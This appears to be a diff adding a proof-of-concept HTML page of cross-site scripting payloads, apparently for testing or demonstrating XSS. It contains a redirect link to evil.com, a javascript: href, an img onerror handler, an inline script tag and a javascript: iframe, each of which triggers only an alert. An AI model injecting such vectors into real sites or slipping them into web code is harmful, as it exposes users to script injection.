@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>PoC XSS</title>
+</head>
+<body>
+
+<h2>Click Payloads</h2>
+
+<!-- 1. Basic redirect payload -->
+<a href="https://evil.com">Click me (redirect)</a>
+
+<br><br>
+
+<!-- 2. JavaScript inside href -->
+<a href="javascript:alert('XSS1')">Click me (JS in href)</a>
+
+<br><br>
+
+<!-- 3. Image with onerror -->
+<img src=x onerror="alert('XSS2')" />
+
+<br><br>
+
+<!-- 4. Auto execution -->
+<script>alert('XSS3')</script>
+
+<br><br>
+
+<!-- 5. Iframe trick -->
+<iframe src="javascript:alert('XSS4')"></iframe>
+
+</body>
+</html>
